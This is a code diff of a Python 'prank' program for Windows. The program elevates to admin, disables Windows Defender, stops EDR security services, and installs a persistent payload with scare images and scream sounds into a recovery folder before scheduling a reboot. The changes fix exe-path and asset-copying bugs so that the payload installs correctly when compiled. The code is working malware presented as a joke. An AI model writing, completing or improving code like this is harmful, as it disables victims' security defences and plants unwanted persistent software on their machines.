@@ -26,34 +26,68 @@ def is_admin():
 def is_compiled():
     return bool(getattr(sys, "frozen", False) or hasattr(sys, "__compiled__"))
 
+def module_path():
+    # fix: реальный путь текущего exe через winapi (работает и в nuitka)
+    try:
+        buf = ctypes.create_unicode_buffer(1024)
+        ctypes.windll.kernel32.GetModuleFileNameW(None, buf, 1024)
+        return buf.value
+    except Exception:
+        return ""
+
 def app_base():
-    if is_compiled():
-        if os.path.exists(os.path.join(APP_DIR, "assets")):
-            return APP_DIR
-        return os.path.dirname(os.path.abspath(sys.executable))
+    # fix: папка с exe (или _internal) — где лежат assets
+    real = module_path()
+    if is_compiled() and real:
+        d = os.path.dirname(os.path.abspath(real))
+        if os.path.isdir(os.path.join(d, "assets")):
+            return d
+        if os.path.isdir(os.path.join(d, "_internal", "assets")):
+            return os.path.join(d, "_internal")
+        return d
     return os.path.dirname(os.path.abspath(__file__))
+
+def real_exe():
+    # fix: не sys.executable (может быть python.exe), а реальный exe
+    if not is_compiled():
+        return sys.executable
+    cands = []
+    if sys.argv and sys.argv[0]:
+        cands.append(os.path.abspath(sys.argv[0]))
+    mp = module_path()
+    if mp:
+        cands.append(os.path.abspath(mp))
+    if sys.executable:
+        cands.append(os.path.abspath(sys.executable))
+    for c in cands:
+        if c and os.path.exists(c) and c.lower().endswith(".exe"):
+            return c
+    return sys.executable
 
 def stable_exe():
     if not is_compiled():
-        # fix: .py не копируем как exe — сразу говорим, что payload неполный
         return sys.executable, list(sys.argv[1:])
+    src = real_exe()
     os.makedirs(APP_DIR, exist_ok=True)
     try:
-        if os.path.abspath(sys.executable) != os.path.abspath(STABLE_EXE):
-            shutil.copy2(sys.executable, STABLE_EXE)
+        if os.path.abspath(src) != os.path.abspath(STABLE_EXE):
+            shutil.copy2(src, STABLE_EXE)
+        log(f"stable_exe: {src} -> {STABLE_EXE}")
     except Exception as e:
         log(f"stable_exe copy FAIL: {e}")
-        return sys.executable, list(sys.argv[1:])
-    src_assets = os.path.join(os.path.dirname(os.path.abspath(sys.executable)), "assets")
+        return src, list(sys.argv[1:])
+    # assets рядом с реальным exe или в _internal
+    base = os.path.dirname(os.path.abspath(src))
+    src_assets = os.path.join(base, "assets")
     if not os.path.isdir(src_assets):
-        cand = os.path.join(os.path.dirname(os.path.abspath(sys.executable)), "_internal", "assets")
+        cand = os.path.join(base, "_internal", "assets")
         if os.path.isdir(cand):
             src_assets = cand
     dst_assets = os.path.join(APP_DIR, "assets")
     if os.path.isdir(src_assets) and not os.path.isdir(dst_assets):
         try:
             shutil.copytree(src_assets, dst_assets)
-            log("stable assets copied")
+            log(f"stable assets: {src_assets} -> {dst_assets}")
         except Exception as e:
             log(f"stable assets FAIL: {e}")
     return STABLE_EXE, list(sys.argv[1:])
@@ -103,10 +137,9 @@ def kill_edr():
             log(f"sc stop {svc} failed rc={r.returncode} (protected)")
 
 def install_recovery_payload():
-    exe = STABLE_EXE if os.path.exists(STABLE_EXE) else sys.executable
-    if not is_compiled():
-        log("WARN: running as .py, not compiled exe — payload incomplete")
-    if not os.path.exists(exe):
+    # fix: берём STABLE_EXE (реальный exe), а не sys.executable
+    exe = STABLE_EXE if os.path.exists(STABLE_EXE) else real_exe()
+    if not exe or not os.path.exists(exe):
         log(f"FATAL: source exe not found: {exe}")
         return None
     base = app_base()
@@ -118,19 +151,21 @@ def install_recovery_payload():
     os.makedirs(payload, exist_ok=True)
     try:
         shutil.copy2(exe, os.path.join(payload, "prank.exe"))
-        log("copied exe to payload")
+        log(f"copied exe to payload: {exe}")
     except Exception as e:
         log(f"copy exe FAIL: {e}")
         return None
+    # fix: assets из app_base(), где реально лежат scare.bmp/scream.wav/icon.ico
     assets_src = os.path.join(base, "assets")
     if os.path.isdir(assets_src):
         try:
             shutil.copytree(assets_src, os.path.join(payload, "assets"), dirs_exist_ok=True)
-            log("copied assets")
+            log(f"copied assets: {assets_src}")
         except Exception as e:
             log(f"copy assets FAIL: {e}")
     else:
         log(f"assets not found at {assets_src}")
+    # _internal (nuitka standalone) — чтобы exe в payload запускался
     internal = os.path.join(base, "_internal")
     if os.path.isdir(internal):
         try:
@@ -138,6 +173,7 @@ def install_recovery_payload():
             log("copied _internal")
         except Exception as e:
             log(f"copy _internal FAIL: {e}")
+    # dll/pyd рядом с exe
     for item in os.listdir(base):
         s = os.path.join(base, item)
         d = os.path.join(payload, item)
@@ -150,6 +186,13 @@ def install_recovery_payload():
     if not os.path.exists(os.path.join(payload, "prank.exe")):
         log("FATAL: prank.exe missing in payload")
         return None
+    # проверка assets в payload
+    for a in ("scare.bmp", "scream.wav"):
+        ap = os.path.join(payload, "assets", a)
+        if os.path.exists(ap):
+            log(f"payload asset ok: {a}")
+        else:
+            log(f"payload asset MISSING: {a}")
     log(f"payload ready: {payload}")
     return payload
 
@@ -179,6 +222,10 @@ def schedule_reboot():
 
 def main():
     log("=== prank start ===")
+    log(f"DBG sys.executable={sys.executable}")
+    log(f"DBG sys.argv[0]={sys.argv[0] if sys.argv else ''}")
+    log(f"DBG module={module_path()}")
+    log(f"DBG compiled={is_compiled()}")
     elevate()
     log("admin ok")
     disable_defender()
